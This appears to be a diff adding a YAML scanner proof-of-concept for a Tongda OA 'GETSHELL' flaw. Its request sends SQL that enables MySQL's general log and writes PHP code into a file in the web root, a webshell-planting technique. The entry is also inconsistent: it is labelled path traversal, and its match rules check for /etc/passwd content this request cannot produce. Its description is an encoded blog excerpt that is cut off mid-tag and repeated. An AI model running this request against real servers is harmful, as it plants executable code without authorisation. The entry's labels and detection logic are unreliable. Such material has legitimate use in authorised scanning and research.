@@ -1,0 +1,131 @@
+Id:
+VulnIde: 'vuln-Tss-6354'
+Name: '通达 OA 三种文件包含 GETSHELL 漏洞复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/general/system/database/sql.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+      Accept: */*
+      Cookie: PHPSESSID=gquvpovtbgsnrnmf65b04qhu11
+      Content-Type: multipart/form-data; boundary=ffa8a9db2f0c70a97fba10db088eca26
+    PostData: |-
+      --ffa8a9db2f0c70a97fba10db088eca26
+      Content-Disposition: form-data;
+      Content-Type: application/octet-stream
+      set global general_log='on';
+      SET global general_log_file='D:/MYOA/webroot/test.php';
+      SELECT '<?php echo(md5(1));unlink(__FILE__);?>';
+      set global general_log='off';
+      --ffa8a9db2f0c70a97fba10db088eca26--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通达 OA 三种文件包含 GETSHELL 漏洞复现
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/wvwKoBVKfx57EVdVqmxdmA"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E推文开头，先学习一下中华人民共和国网络安全法，大家要做一名合法的白帽子，不要做一些违法乱纪的事情。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://www.cto.ac.cn/thread-106.htm
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692741333037.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692741581316.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692742129554.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E本推文仅用于信息防御技术教学，切勿用于其他用途，有侵权或者存在危害性，请联系我进行删除。%3C/p%3E
+  %3Cp%3E今天是平安夜%3C/p%3E
+  %3Cp%3E不会吧，不会吧%3C/p%3E
+  %3Cp%3E这么晚还有人搞安全？%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692743116152.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E不会吧，不会吧%3C/p%3E
+  %3Cp%3E还没有人收到 plmm 的苹果？%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692743719663.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E...%3C/p%3E
+  %3Cp%3E今天复现通达 OA 的文件包含 GETSHELL%3C/p%3E
+  %3Cp%3E通达 OA 版本是 2017 版%3C/p%3E
+  %3Cp%3Efofa 的搜索语法为%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-12635）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112635
+  https://mp.weixin.qq.com/s/wvwKoBVKfx57EVdVqmxdmA
+  http://mp.weixin.qq.com/s?__biz=MzI1NTM4ODIxMw==&mid=2247484804&idx=2&sn=519ae0a642c285df646907eedf7b2b3a&chksm=ea37fadedd4073c87f3bfa844d08479b2d9657c3102e169fb8f13eecba1626db9de67dd36d27&scene=21#wechat_redirect
+  http://mp.weixin.qq.com/s?__biz=MzI1NTM4ODIxMw==&mid=2247485796&idx=1&sn=8e78cb0c7779307b1ae4bd1aac47c1f1&chksm=ea37f63edd407f2838e730cd958be213f995b7020ce1c5f96109216d52fa4c86780f3f34c194&scene=21#wechat_redirect
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达 OA 三种文件包含 GETSHELL 漏洞复现
+    Description: |
+      【语料描述】通达 OA 三种文件包含 GETSHELL 漏洞复现
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/wvwKoBVKfx57EVdVqmxdmA"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E推文开头，先学习一下中华人民共和国网络安全法，大家要做一名合法的白帽子，不要做一些违法乱纪的事情。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://www.cto.ac.cn/thread-106.htm
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692741333037.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692741581316.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692742129554.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E本推文仅用于信息防御技术教学，切勿用于其他用途，有侵权或者存在危害性，请联系我进行删除。%3C/p%3E
+      %3Cp%3E今天是平安夜%3C/p%3E
+      %3Cp%3E不会吧，不会吧%3C/p%3E
+      %3Cp%3E这么晚还有人搞安全？%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692743116152.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E不会吧，不会吧%3C/p%3E
+      %3Cp%3E还没有人收到 plmm 的苹果？%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719692743719663.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E...%3C/p%3E
+      %3Cp%3E今天复现通达 OA 的文件包含 GETSHELL%3C/p%3E
+      %3Cp%3E通达 OA 版本是 2017 版%3C/p%3E
+      %3Cp%3Efofa 的搜索语法为%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-12635）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-12635)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-12635). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
